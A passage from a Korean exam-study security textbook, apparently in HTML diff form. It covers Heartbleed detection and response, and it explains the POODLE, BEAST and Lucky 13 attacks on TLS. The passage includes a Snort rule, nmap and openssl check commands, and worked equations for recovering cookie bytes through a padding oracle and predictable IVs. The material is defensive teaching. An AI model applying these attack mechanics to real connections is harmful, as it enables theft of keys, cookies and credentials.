+<li>응답 첫 레코드 <code>18 03 02 40 00</code>: 하트비트, 길이 16,384. 이어지는 <code>02 40 00</code>은 응답 타입과 같은 payload_length다. 그 뒤가 서버 메모리다. <code>47 45 54 20 2f 6d 79 70 61 67 65</code>는 ASCII로 <code>GET /mypage</code>, 다른 사용자의 HTTP 요청 조각이다.</li>
+<li>둘째 레코드 <code>18 03 02 00 13</code>: 길이 19(0x13)바이트. 16,403바이트의 응답 메시지가 16,384 + 19로 나뉘었다. 레코드 헤더 5바이트 두 개를 더한 16,413바이트가 TCP(Transmission Control Protocol)로 나갔다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 240" role="img" aria-labelledby="k19f10t" xmlns="http://www.w3.org/2000/svg"><title id="k19f10t">Heartbleed의 트래픽 모양</title><defs><marker id="k19f10a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f10b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="20" width="120" height="190" rx="6" class="bx-cipher"/><text x="80" y="115" class="t-c t-b">공격자</text>
+<rect x="580" y="20" width="120" height="190" rx="6" class="bx-plain"/><text x="640" y="115" class="t-c t-b">취약 서버</text>
+<path d="M140 50 L578 50" class="ln" marker-end="url(#k19f10a)"/><text x="360" y="42" class="t-c t-s">ClientHello / ServerHello …</text>
+<path d="M140 90 L578 90" class="ln-bad" marker-end="url(#k19f10b)"/><text x="360" y="82" class="t-c t-sb">하트비트 요청: 레코드 3B, 주장 16,384B</text>
+<rect x="160" y="110" width="400" height="56" rx="4" class="bx-cipher"/>
+<path d="M578 138 L562 138" class="ln-bad" marker-end="url(#k19f10b)"/>
+<text x="360" y="134" class="t-c t-b">하트비트 응답 16,384B + 19B</text>
+<text x="360" y="154" class="t-c t-s">← 서버 메모리</text>
+<path d="M160 138 L142 138" class="ln-bad" marker-end="url(#k19f10b)"/>
+<path d="M140 190 L578 190" class="ln-bad" marker-end="url(#k19f10b)"/><text x="360" y="182" class="t-c t-sb">요청 반복(다른 메모리 영역)</text>
+<text x="360" y="228" class="t-c t-s">탐지 기준: 타입 24 레코드에서 요청 길이 ≪ 응답 길이, 짧은 간격의 반복</text>
+</svg>
+<figcaption><b>그림 K19-10</b> Heartbleed의 트래픽 모양. 요청과 응답의 크기 비가 1,000배를 넘는다. 웹 서버 접근 로그에는 아무것도 남지 않는다.</figcaption>
+</figure>
+
+<pre><code>alert tcp $HOME_NET 443 -> $EXTERNAL_NET any (msg:"TLS heartbeat response over 128 bytes - possible Heartbleed"; flow:to_client,established; content:"|18 03|"; depth:2; byte_test:2,>,128,1,relative; classtype:attempted-recon; sid:1001902; rev:1;)</code></pre>
+<ul>
+<li>서버 → 클라이언트 방향에서 세그먼트(Segment) 맨 앞 두 바이트가 <code>18 03</code>(하트비트, TLS 계열 버전)인 것을 고른다.</li>
+<li><code>byte_test</code>의 인자 순서는 <code>읽을 바이트 수, 연산자, 비교값, 오프셋, relative</code>다(<a href="k16-security-devices.html">CHAPTER 16</a>). 여기서는 2바이트를 읽어(<code>2</code>), 128보다 큰지(<code>&gt;,128</code>) 본다. 읽기 시작점은 앞 content가 끝난 곳(<code>relative</code>)에서 1바이트 뒤(<code>1</code>)다. <code>18 03</code> 다음 1바이트는 부 버전(<code>03</code> 등)이므로, 그것을 건너뛴 2바이트가 곧 레코드 길이다. 정상 하트비트 응답은 수십 바이트 수준이다.</li>
+<li>단순화한 규칙이다. 레코드가 TCP 세그먼트 맨 앞에 올 때만 맞는다. 운영 규칙은 요청 쪽(payload_length와 레코드 길이 비교)과 함께 쓴다.</li>
+</ul>
+
+<h3>서버 점검</h3>
+
+<pre><code>$ nmap -p 443 --script ssl-heartbleed 192.0.2.10
+PORT    STATE SERVICE
+443/tcp open  https
+| ssl-heartbleed:
+|   VULNERABLE:
+|   The Heartbleed Bug is a serious vulnerability in the popular OpenSSL cryptographic software library. …(생략)
+|     State: VULNERABLE
+|     Risk factor: High
+|     Description:
+|       …(생략)
+|     References:
+|       https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2014-0160
+|_      …(생략)</code></pre>
+<ul>
+<li><code>State: VULNERABLE</code>: 스크립트가 하트비트를 보내 길이가 맞지 않는 응답을 받았다. 서버가 취약하다. 수정된 서버는 이 항목 자체를 출력하지 않는다.</li>
+<li>HTTPS(HTTP over TLS)만 보지 않는다. 같은 OpenSSL을 쓰는 메일(465·993·995), VPN, 관리 콘솔 포트도 같은 스크립트로 점검한다.</li>
+</ul>
+
+<pre><code># openssl version
+OpenSSL 1.0.1e-fips 11 Feb 2013
+# rpm -q --changelog openssl | grep CVE-2014-0160
+(수정 항목이 한 줄 나오면 수정판, 아무것도 없으면 취약)
+# lsof -n 2>/dev/null | grep -E 'libssl|libcrypto' | grep DEL
+httpd     1432   root  DEL   REG  253,0   2228302 /usr/lib64/libssl.so.1.0.1e
+master    1650   root  DEL   REG  253,0   2228302 /usr/lib64/libssl.so.1.0.1e</code></pre>
+<ul>
+<li><code>openssl version</code>: 1.0.1e. 상류 기준으로는 취약 범위(1.0.1~1.0.1f)지만, 배포판은 버전 문자열을 그대로 두고 수정만 넣는다. 그래서 다음 줄의 변경 기록으로 판정한다. 반대로 상류 1.0.1g 이상이 찍히면 수정판이다.</li>
+<li><code>lsof … | grep DEL</code>: 디스크에서 지워진(업데이트로 교체된) 옛 라이브러리를 아직 메모리에 물고 있는 프로세스다. httpd와 master(Postfix 메일 서버의 주 프로세스. COMMAND 열에는 서비스 이름이 아닌 프로세스 이름이 찍힌다)가 <strong>패치 전 코드로 계속 돌고 있다</strong>. 라이브러리를 업데이트해도 재시작하지 않으면 취약하다.</li>
+</ul>
+
+<h3>대응 순서</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 230" role="img" aria-labelledby="k19f11t" xmlns="http://www.w3.org/2000/svg"><title id="k19f11t">Heartbleed 대응 순서</title><defs><marker id="k19f11a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="15" y="30" width="125" height="80" rx="6" class="bx-proc"/><text x="77" y="58" class="t-c t-b">① 패치</text><text x="77" y="82" class="t-c t-s">OpenSSL 수정판</text><text x="77" y="100" class="t-c t-s">(또는 하트비트 제거)</text>
+<rect x="157" y="30" width="125" height="80" rx="6" class="bx-proc"/><text x="219" y="58" class="t-c t-b">② 재시작</text><text x="219" y="82" class="t-c t-s">libssl 쓰는</text><text x="219" y="100" class="t-c t-s">모든 서비스</text>
+<rect x="299" y="30" width="125" height="80" rx="6" class="bx-key"/><text x="361" y="58" class="t-c t-b">③ 새 키</text><text x="361" y="82" class="t-c t-s">새 개인키·CSR</text><text x="361" y="100" class="t-c t-s">인증서 재발급</text>
+<rect x="441" y="30" width="125" height="80" rx="6" class="bx-key"/><text x="503" y="58" class="t-c t-b">④ 폐기</text><text x="503" y="82" class="t-c t-s">옛 인증서</text><text x="503" y="100" class="t-c t-s">폐기 요청</text>
+<rect x="583" y="30" width="125" height="80" rx="6" class="bx-plain"/><text x="645" y="58" class="t-c t-b">⑤ 사용자</text><text x="645" y="82" class="t-c t-s">세션 무효화</text><text x="645" y="100" class="t-c t-s">비밀번호 변경</text>
+<path d="M140 70 L155 70" class="ln" marker-end="url(#k19f11a)"/><path d="M282 70 L297 70" class="ln" marker-end="url(#k19f11a)"/><path d="M424 70 L439 70" class="ln" marker-end="url(#k19f11a)"/><path d="M566 70 L581 70" class="ln" marker-end="url(#k19f11a)"/>
+<rect x="15" y="140" width="690" height="70" rx="6" class="bx-cipher"/>
+<text x="360" y="166" class="t-c t-b">순서가 바뀌면</text>
+<text x="360" y="190" class="t-c t-sk">③을 ①②보다 먼저 하면 새 키도 아직 취약한 프로세스 메모리에 올라가 다시 샌다</text>
+</svg>
+<figcaption><b>그림 K19-11</b> Heartbleed 대응 순서. 패치와 재시작으로 누출을 멈춘 뒤에 키를 바꿔야 새 키가 안전하다. 옛 키는 이미 샜다고 가정하므로 재사용하지 않는다.</figcaption>
+</figure>
+
+<pre><code># openssl req -new -newkey rsa:2048 -nodes \
+      -keyout /etc/pki/tls/private/www.example.com-2014.key \
+      -out /etc/pki/tls/www.example.com-2014.csr -subj "/CN=www.example.com"</code></pre>
+<ul>
+<li><code>-newkey rsa:2048</code>: 새 2048비트 RSA 키 쌍(Key Pair)을 만든다. <strong>옛 키로 CSR을 다시 만드는 것(<code>-key old.key</code>)은 소용없다.</strong> 인증서만 새것이고 키는 샌 그대로다.</li>
+<li><code>-nodes</code>: 개인키 파일을 암호화하지 않고 저장한다(서비스가 재시작 때 암호를 묻지 않게). 대신 파일 권한을 600으로 둔다.</li>
+<li>CSR을 CA(Certification Authority)에 내 새 인증서를 받고, 옛 인증서는 폐기를 요청해 CRL(Certificate Revocation List)·OCSP(Online Certificate Status Protocol)에 올라가게 한다.</li>
+</ul>
+
+<div class="tip"><strong>답안 쓰는 법 — Heartbleed 서술형</strong>
+<ul>
+<li>원리: "OpenSSL의 하트비트 확장이 요청의 payload_length를 실제 레코드 길이와 비교하지 않아, 주장한 길이만큼(최대 64KB) 서버 메모리를 응답에 담아 보내는 버퍼 과다 읽기 취약점."</li>
+<li>영향: 개인키·세션 쿠키·계정 정보 유출, 서버 로그에 흔적이 남지 않음.</li>
+<li>대응: OpenSSL 1.0.1g 이상(또는 배포판 수정판)으로 업데이트 → 관련 서비스 재시작 → 새 개인키로 인증서 재발급 → 옛 인증서 폐기 → 세션 무효화·비밀번호 변경. 즉시 패치가 어렵다면 하트비트를 뺀 빌드(컴파일 옵션 <code>-DOPENSSL_NO_HEARTBEATS</code>)도 임시 조치가 된다.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>"인증서 재발급"만 쓰고 "새 개인키"를 빠뜨리면 감점이다. 새어 나간 것은 키다.</li>
+<li><code>openssl version</code>이 1.0.1e라는 사실만으로 "취약"이라 단정하지 않는다(배포판 백포트). 반대로 수정판을 설치했어도 재시작하지 않은 프로세스는 취약하다.</li>
+<li>전방향 안전성(PFS, Perfect Forward Secrecy)을 주는 스위트를 썼다면 키가 새어도 <strong>과거에 녹화된</strong> 세션은 해독되지 않는다. 그러나 메모리에서 바로 샌 쿠키·비밀번호는 PFS와 상관없다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 7 -->
+<h2 id="s7">7. 다운그레이드와 CBC 패딩: POODLE·BEAST·Lucky 13</h2>
+
+<p><strong>정의.</strong> 다운그레이드 공격(Downgrade Attack)은 양쪽이 더 강한 버전·알고리즘을 지원하는데도 중간자가 협상에 끼어들어 약한 쪽을 쓰게 만드는 공격이다. POODLE(CVE-2014-3566)은 이 방법으로 연결을 SSL 3.0까지 끌어내린 뒤, SSL 3.0의 CBC(Cipher Block Chaining) 패딩이 검증되지 않는 점을 패딩 오라클(Padding Oracle)로 써서 쿠키를 한 바이트씩 복원한다. BEAST(CVE-2011-3389)는 SSL 3.0·TLS 1.0의 CBC가 다음 레코드의 초기화 벡터(IV, Initialization Vector)를 미리 알 수 있게 만든 점을 쓴다. Lucky 13(Lucky Thirteen)은 CBC 레코드의 MAC 검사에 걸리는 시간이 패딩 길이에 따라 달라지는 점을 재는 타이밍 부채널(Timing Side Channel) 공격이다. 세 공격 모두 공격자는 <strong>중간자 위치</strong>에 있어야 하고, 피해자의 브라우저가 공격자가 고른 요청을 반복해서 보내게 만들 수 있어야 한다(예: 공격자 페이지의 스크립트). 세 공격 모두 MAC을 먼저 계산하고 패딩을 붙여 CBC로 암호화하는 옛 레코드 구조를 노리므로, 공통 해결은 TLS 1.2 이상에서 AEAD(Authenticated Encryption with Associated Data) 스위트를 쓰는 것이다. AEAD는 암호화와 무결성(Integrity) 검사를 한 번에 처리하는 방식으로, 따로 검사할 패딩이나 연쇄 IV가 없다(예: 스위트 이름에 GCM[Galois/Counter Mode]이 들어간 것). 원리 표는 <a href="../../pilgi/vol2-concepts/s21-vpn-wireless-concept.html#s8">필기 SECTION 21의 8절</a>에 있다.</p>
+
+<div class="motive"><strong>왜 다운그레이드가 통했나</strong>
+2010년대 초 브라우저는 TLS 1.2로 접속하다 실패하면 TLS 1.1, 1.0, SSL 3.0 순서로 다시 시도했다. TLS 버전 협상을 제대로 구현하지 못한 옛 서버와 장비가 많아서, 실패를 "버전 문제"로 보고 낮춰 보는 것이 호환성을 지키는 방법이었다. 이 재시도는 TLS 핸드셰이크 바깥의 브라우저 동작이라 TLS의 무결성 보호(Finished 메시지의 전체 대화 검증)가 미치지 못했다. 중간자는 TCP 연결을 몇 번 끊기만 하면 된다. 결과적으로 서버가 SSL 3.0을 켜 두고 있는 한, 양쪽이 TLS 1.2를 지원해도 연결 강도는 SSL 3.0이었다. 해결책은 두 갈래였다. 서버와 클라이언트에서 SSL 3.0을 끄는 것, 그리고 재시도임을 알리는 신호인 TLS_FALLBACK_SCSV(Signaling Cipher Suite Value)로 서버가 부당한 하향을 거부하게 하는 것이다. TLS 1.3은 서버 무작위 값에 하향 감지용 표식을 넣어 이 문제를 규격 안에서 다룬다. 그래서 양쪽이 모두 TLS 1.3을 지원하면 SCSV 없이도 하향이 감지된다. SCSV는 TLS 1.2 이하끼리의 재시도를 위한 장치로 남는다.
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 330" role="img" aria-labelledby="k19f12t" xmlns="http://www.w3.org/2000/svg"><title id="k19f12t">브라우저의 버전 재시도를 이용한 다운그레이드</title><defs><marker id="k19f12a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f12b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="30" y="14" width="120" height="34" rx="6" class="bx-plain"/><text x="90" y="36" class="t-c t-b">브라우저</text>
+<rect x="300" y="14" width="120" height="34" rx="6" class="bx-cipher"/><text x="360" y="36" class="t-c t-b">중간자</text>
+<rect x="570" y="14" width="120" height="34" rx="6" class="bx-plain"/><text x="630" y="36" class="t-c t-b">서버</text>
+<path d="M90 48 L90 320 M360 48 L360 320 M630 48 L630 320" class="ln-thin"/>
+<path d="M90 76 L352 76" class="ln" marker-end="url(#k19f12a)"/><text x="200" y="70" class="t-c t-s">ClientHello TLS 1.2</text>
+<text x="372" y="80" class="t-sb">연결 끊음(RST)</text>
+<path d="M90 116 L352 116" class="ln" marker-end="url(#k19f12a)"/><text x="200" y="110" class="t-c t-s">재시도 TLS 1.1</text>
+<text x="372" y="120" class="t-sb">연결 끊음</text>
+<path d="M90 156 L352 156" class="ln" marker-end="url(#k19f12a)"/><text x="200" y="150" class="t-c t-s">재시도 TLS 1.0</text>
+<text x="372" y="160" class="t-sb">연결 끊음</text>
+<path d="M90 196 L622 196" class="ln-bad" marker-end="url(#k19f12b)"/><text x="200" y="190" class="t-c t-sb">재시도 SSL 3.0</text><text x="500" y="190" class="t-c t-s">그대로 통과</text>
+<path d="M630 236 L98 236" class="ln-bad" marker-end="url(#k19f12b)"/><text x="360" y="230" class="t-c t-sb">ServerHello SSL 3.0 (서버가 SSL 3.0을 켜 둠)</text>
+<rect x="150" y="256" width="420" height="52" rx="6" class="bx-cipher"/>
+<text x="360" y="278" class="t-c t-b">SSL 3.0 + CBC로 연결 성립</text>
+<text x="360" y="298" class="t-c t-s">→ 패딩 오라클로 쿠키 복원(그림 K19-13)</text>
+</svg>
+<figcaption><b>그림 K19-12</b> 브라우저의 버전 재시도(fallback)를 이용한 다운그레이드. 공격자는 암호를 건드리지 않고 연결만 끊는다. 서버에서 SSL 3.0을 끄면 마지막 단계가 실패한다.</figcaption>
+</figure>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="k19f13t" xmlns="http://www.w3.org/2000/svg"><title id="k19f13t">SSL 3.0 CBC 패딩과 POODLE의 블록 바꿔치기</title><defs><marker id="k19f13a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="20" y="22" class="t-b">레코드 평문(블록 16바이트, 마지막 블록이 통째로 패딩이 되게 길이를 맞춤)</text>
+<rect x="20" y="34" width="140" height="40" rx="3" class="bx-plain"/><text x="90" y="59" class="t-c t-s">… GET /x HTTP/1.1</text>
+<rect x="160" y="34" width="170" height="40" rx="3" class="bx-key"/><text x="245" y="59" class="t-c t-s">블록 i: …Cookie: s=<tspan class="t-b">?</tspan></text>
+<rect x="330" y="34" width="190" height="40" rx="3" class="bx-plain"/><text x="425" y="59" class="t-c t-s">… 본문 · MAC</text>
+<rect x="520" y="34" width="180" height="40" rx="3" class="bx-note"/><text x="610" y="59" class="t-c t-s">패딩 15바이트 + [15]</text>
+<text x="245" y="92" class="t-c t-s">알고 싶은 바이트를 블록 끝에 둠</text>
+<text x="610" y="92" class="t-c t-s">SSL 3.0은 마지막 바이트만 검사</text>
+<text x="20" y="128" class="t-b">공격자가 암호문의 마지막 블록 자리에 블록 i의 암호문 Cᵢ를 복사</text>
+<rect x="20" y="140" width="140" height="40" rx="3" class="bx"/><text x="90" y="165" class="t-c t-s">C₁ …</text>
+<rect x="160" y="140" width="170" height="40" rx="3" class="bx-key"/><text x="245" y="165" class="t-c t-sk">Cᵢ</text>
+<rect x="330" y="140" width="190" height="40" rx="3" class="bx"/><text x="425" y="165" class="t-c t-sk">… Cₙ₋₁</text>
+<rect x="520" y="140" width="180" height="40" rx="3" class="bx-cipher"/><text x="610" y="165" class="t-c t-sk">Cᵢ (원래 Cₙ 자리)</text>
+<path d="M245 182 C245 210 610 210 610 186" class="ln-bad-dash" marker-end="url(#k19f13a)"/>
+<rect x="20" y="226" width="680" height="62" rx="6" class="bx-proc"/>
+<text x="360" y="248" class="t-c t-sk">서버: 마지막 블록 복호 = D(Cᵢ) ⊕ Cₙ₋₁, 그 마지막 바이트가 15일 때만 수락(확률 약 1/256)</text>
+<text x="360" y="272" class="t-c t-sk">수락되면 Pᵢ의 마지막 바이트 = 15 ⊕ Cₙ₋₁[15] ⊕ Cᵢ₋₁[15] → 쿠키 한 바이트 확정</text>
+</svg>
+<figcaption><b>그림 K19-13</b> POODLE의 블록 바꿔치기(단순화). SSL 3.0은 패딩 바이트 내용을 검사하지 않고 MAC은 패딩을 덮지 않으므로, 마지막 바이트만 맞으면 레코드가 수락된다. 수락·거절(연결 끊김) 자체가 한 바이트의 정보를 준다.</figcaption>
+</figure>
+
+<div class="deep"><strong>심화 — POODLE의 식과 비용</strong>
+<p>CBC 복호는 Pⱼ = D(Cⱼ) ⊕ Cⱼ₋₁이다. 공격자가 마지막 블록 자리에 Cᵢ를 넣으면 서버는 그 블록을 D(Cᵢ) ⊕ Cₙ₋₁로 복호한다. 블록 크기가 16바이트이고 패딩이 블록 하나를 채우도록 길이를 맞춰 두었으므로, 서버는 이 블록의 마지막 바이트가 15(패딩 길이)일 때만 MAC 검사를 통과시킨다. Dᵢ = D(Cᵢ)라 두고 블록의 마지막 바이트를 [15]로 적으면, 그 사건이 일어났을 때 다음 두 식이 성립한다.</p>
+<p class="eq">Dᵢ[15] = 15 ⊕ Cₙ₋₁[15]</p>
+<p class="eq">Pᵢ[15] = Dᵢ[15] ⊕ Cᵢ₋₁[15] = 15 ⊕ Cₙ₋₁[15] ⊕ Cᵢ₋₁[15]</p>
+<p>마지막 식의 오른쪽은 모두 공격자가 본 암호문(Ciphertext) 값이다.</p>
+<p>시도가 틀리면 연결이 끊기고, 새 연결은 세션 키와 IV가 다르다. 그래서 D(Cᵢ) ⊕ Cₙ₋₁의 마지막 바이트는 시도마다 사실상 무작위다. 한 번에 맞을 확률은 1/256이고, 바이트 하나에 평균 256번의 요청이 든다. 공격자는 요청 경로 길이를 한 글자씩 늘려 쿠키의 다음 바이트를 블록 끝으로 밀어 넣으며 이 과정을 되풀이한다. TLS 1.0 이상은 패딩 바이트가 모두 패딩 길이 값과 같아야 한다고 정해 이 공격을 막지만, 그 검사를 빠뜨린 TLS 구현에서는 같은 공격이 통한 사례가 있다. 결국 이 계열의 근본 해결은 MAC-then-Encrypt CBC를 버리고 AEAD를 쓰는 것이다.</p>
+</div>
+
+<h3>TLS_FALLBACK_SCSV</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 250" role="img" aria-labelledby="k19f14t" xmlns="http://www.w3.org/2000/svg"><title id="k19f14t">TLS_FALLBACK_SCSV로 부당한 하향을 거부</title><defs><marker id="k19f14a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f14b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="30" y="14" width="120" height="34" rx="6" class="bx-plain"/><text x="90" y="36" class="t-c t-b">브라우저</text>
+<rect x="300" y="14" width="120" height="34" rx="6" class="bx-cipher"/><text x="360" y="36" class="t-c t-b">중간자</text>
+<rect x="550" y="14" width="160" height="34" rx="6" class="bx-proc"/><text x="630" y="36" class="t-c t-b">서버(최고 TLS 1.2)</text>
+<path d="M90 48 L90 216 M360 48 L360 216 M630 48 L630 216" class="ln-thin"/>
+<path d="M90 76 L352 76" class="ln" marker-end="url(#k19f14a)"/><text x="200" y="70" class="t-c t-s">ClientHello TLS 1.2</text><text x="372" y="80" class="t-sb">끊음</text>
+<path d="M90 120 L622 120" class="ln" marker-end="url(#k19f14a)"/><text x="230" y="106" class="t-c t-s">재시도 TLS 1.1</text><text x="230" y="134" class="t-c t-sb">+ 스위트 목록에 0x5600(SCSV)</text>
+<rect x="430" y="140" width="270" height="40" rx="6" class="bx-proc"/><text x="565" y="158" class="t-c t-sk">"나는 1.2까지 되는데 재시도 표식이</text><text x="565" y="174" class="t-c t-sk">붙은 1.1이 왔다 → 하향 공격"</text>
+<path d="M630 206 L98 206" class="ln-bad" marker-end="url(#k19f14b)"/><text x="360" y="200" class="t-c t-sb">Alert: inappropriate_fallback(86), 연결 중단</text>
+<text x="360" y="234" class="t-c t-s">재시도가 막히므로 SSL 3.0까지 내려가지 못한다</text>
+</svg>
+<figcaption><b>그림 K19-14</b> TLS_FALLBACK_SCSV(Signaling Cipher Suite Value). 실제 암호 스위트가 아니라 "이것은 재시도다"라는 신호를 스위트 목록에 끼워 보낸다. 서버는 자기가 지원하는 최고 버전보다 낮은 재시도면 거부한다.</figcaption>
+</figure>
+
+<pre><code>$ openssl s_client -connect www.example.com:443 -tls1_1 -fallback_scsv &lt;/dev/null
+…:error:…:SSL routines:…:tlsv1 alert inappropriate fallback:…:SSL alert number 86</code></pre>
+<ul>
+<li><code>-fallback_scsv</code>: ClientHello에 SCSV 신호를 넣는다. <code>-tls1_1</code>과 함께 쓰면 "TLS 1.1 재시도"를 흉내 낸다.</li>
+<li><code>SSL alert number 86</code>: 서버가 inappropriate_fallback 경고로 거부했다. 서버가 TLS 1.2 이상을 지원하고 SCSV를 처리한다는 뜻이다(<strong>양호</strong>). 접속이 성립하면 SCSV를 처리하지 않는 서버다.</li>
+<li>서버가 TLS 1.1을 아예 끈 경우에는 경고 번호가 70(protocol_version)으로 나온다. 이것도 양호지만 SCSV 처리 여부는 알 수 없다. 최신 OpenSSL은 클라이언트 쪽에서 TLS 1.1을 막아 서버에 닿기 전에 오류가 날 수 있다(<a href="k08-vpn-tls-wireless.html#s8">CHAPTER 08의 8절</a>).</li>
+</ul>
+
+<h3>BEAST와 Lucky 13</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 270" role="img" aria-labelledby="k19f15t" xmlns="http://www.w3.org/2000/svg"><title id="k19f15t">TLS 1.0의 연쇄 IV와 TLS 1.1의 명시적 IV</title><defs><marker id="k19f15a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="20" y="22" class="t-b">SSL 3.0 · TLS 1.0: 다음 레코드의 IV = 앞 레코드의 마지막 암호문 블록</text>
+<rect x="20" y="36" width="300" height="44" rx="4" class="bx"/><text x="120" y="63" class="t-c t-s">레코드 1: … C₇</text>
+<rect x="250" y="40" width="64" height="36" rx="3" class="bx-key"/><text x="282" y="63" class="t-c t-sk">C₈</text>
+<rect x="400" y="36" width="300" height="44" rx="4" class="bx"/><text x="550" y="63" class="t-c t-s">레코드 2: IV = C₈ (이미 공개됨)</text>
+<path d="M314 58 L398 58" class="ln-bad" marker-end="url(#k19f15a)"/>
+<rect x="20" y="96" width="680" height="54" rx="6" class="bx-cipher"/>
+<text x="360" y="118" class="t-c t-sk">공격자는 다음 IV를 미리 안다 → 첫 블록 평문을 G ⊕ Cᵢ₋₁ ⊕ C₈로 골라 넣으면</text>
+<text x="360" y="140" class="t-c t-sk">암호문 = E(G ⊕ Cᵢ₋₁). 이것이 목표 블록 Cᵢ와 같으면 추측 G = Pᵢ 확인</text>
+<text x="20" y="184" class="t-b">TLS 1.1 이상: 레코드마다 새 무작위 IV를 명시해 함께 보냄</text>
+<rect x="20" y="198" width="140" height="44" rx="4" class="bx-proc"/><text x="90" y="225" class="t-c t-s">IV(무작위)</text>
+<rect x="160" y="198" width="540" height="44" rx="4" class="bx"/><text x="430" y="225" class="t-c t-s">암호문 블록들 … → 다음 IV를 예측할 수 없으므로 위 계산 불가</text>
+</svg>
+<figcaption><b>그림 K19-15</b> BEAST가 쓴 약점. 선택 평문(Chosen Plaintext)을 넣을 수 있는 공격자에게 예측 가능한 IV는 "추측이 맞았는지 확인하는 장치"가 된다. 쿠키를 한 바이트씩 블록 경계에 맞춰 추측한다(단순화).</figcaption>
+</figure>
+
+<p>그림의 식을 한 줄씩 풀면 다음과 같다. CBC 암호화는 Cⱼ = E(Pⱼ ⊕ Cⱼ₋₁)이다. 공격자는 앞서 녹화한 레코드에서 쿠키가 든 블록 Cᵢ와 그 앞 블록 Cᵢ₋₁을 알고 있다. 요청 경로 길이를 조절해 이 블록의 평문 Pᵢ가 "이미 아는 15바이트 + 모르는 쿠키 1바이트"가 되게 맞춰 두었다. G는 공격자의 추측(16바이트 블록, 마지막 바이트만 바꿔 가며 시도)이다. TLS 1.0에서는 다음 레코드의 IV가 방금 보낸 레코드의 마지막 암호문 블록 C₈이므로, 공격자는 그 값을 이미 알고 있다. 공격자가 피해자 브라우저로 하여금 다음 레코드의 첫 평문 블록을 G ⊕ Cᵢ₋₁ ⊕ C₈로 보내게 하면, 암호화 과정에서 IV C₈이 한 번 더 XOR되어 지워진다.</p>
+<p class="eq">E(G ⊕ Cᵢ₋₁ ⊕ C₈ ⊕ C₈) = E(G ⊕ Cᵢ₋₁)</p>
+<p>공격자는 회선에서 이 결과를 본다. G가 Pᵢ와 같으면 결과는 E(Pᵢ ⊕ Cᵢ₋₁), 곧 녹화해 둔 Cᵢ와 똑같다. 같으면 추측이 맞은 것이고, 다르면 G의 마지막 바이트를 바꿔 다시 보낸다. 모르는 것이 1바이트이므로 최대 256번이면 맞힌다. TLS 1.1 이상은 레코드마다 무작위 IV를 새로 보내므로 공격자가 C₈ 자리의 값을 미리 알 수 없고, 이 상쇄가 일어나지 않는다.</p>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>구분</th><th>POODLE</th><th>BEAST</th><th>Lucky 13</th></tr></thead>
+<tbody>
+<tr><th>대상</th><td>SSL 3.0 CBC</td><td>SSL 3.0·TLS 1.0 CBC</td><td>TLS CBC(MAC 후 암호화) 구현</td></tr>
+<tr><th>약점</th><td>패딩 내용 미검사 + 버전 하향</td><td>예측 가능한 IV</td><td>패딩 길이에 따라 MAC 계산 시간이 달라짐(타이밍 부채널)</td></tr>
+<tr><th>공격자 조건</th><td>중간자 + 피해자 브라우저가 요청 반복</td><td>중간자 + 선택 평문 주입</td><td>중간자 + 매우 많은 시도·정밀한 시간 측정</td></tr>
+<tr><th>서버 조치</th><td>SSL 3.0 끄기, SCSV 지원</td><td>TLS 1.0 끄기(1.2 이상)</td><td>수정판 라이브러리(상수 시간 구현[Constant-time Implementation]), AEAD 스위트 우선</td></tr>
+<tr><th>점검</th><td><code>nmap --script ssl-poodle</code>, ssl-enum-ciphers의 SSLv3 항목</td><td>ssl-enum-ciphers의 TLSv1.0 항목</td><td>라이브러리 버전·CBC 스위트 허용 여부</td></tr>
+</tbody>
+</table>
+</div>
+
+<p>Lucky 13이라는 이름은 TLS가 MAC을 계산할 때 앞에 붙이는 13바이트[순서 번호(Sequence Number) 8 + 레코드 헤더 5]에서 왔다. MAC에 쓰는 해시[SHA-1(Secure Hash Algorithm 1) 등]는 64바이트 블록 단위로 압축 함수를 돌린다. 서버가 패딩 길이를 얼마로 읽느냐에 따라 MAC을 계산할 데이터 길이가 달라지고, 13 + 데이터 길이가 블록 경계를 넘느냐에 따라 압축 함수가 한 번 더 돌거나 덜 돈다. 이 한 번의 차이가 응답 시간에 드러난다. 답안에는 "패딩 길이에 따라 MAC 계산 시간이 달라지는 타이밍 부채널" 한 줄이면 된다.</p>
+
+<div class="tip"><strong>답안 쓰는 법 — POODLE 대응</strong>
+<ul>
